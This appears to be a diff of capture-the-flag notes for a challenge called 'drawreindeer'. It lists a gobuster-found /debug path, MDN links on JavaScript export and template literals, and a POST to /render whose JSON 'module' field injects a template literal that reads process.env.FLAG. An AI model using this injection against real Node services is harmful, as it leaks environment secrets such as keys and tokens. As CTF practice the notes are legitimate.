@@ -1,4 +1,7 @@
 gobuster: http://drawreindeer.norwayeast.azurecontainer.io:3000/debug
 
+https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Statements/export
+https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Template_literals
+
 POST http://drawreindeer.norwayeast.azurecontainer.io:3000/render
 {"module":"{script: `${process.env.FLAG} 5`}"}
